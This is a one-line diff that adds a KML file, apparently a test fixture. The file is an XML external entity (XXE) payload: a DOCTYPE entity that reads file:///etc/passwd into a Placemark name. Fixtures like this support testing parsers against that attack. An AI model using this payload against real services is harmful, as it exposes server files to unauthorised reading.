@@ -1,0 +1,1 @@
+<?xml version="1.0"?><!DOCTYPE kml [<!ENTITY xxe SYSTEM "file:///etc/passwd">]><kml><Placemark><name>&xxe;</name></Placemark></kml>
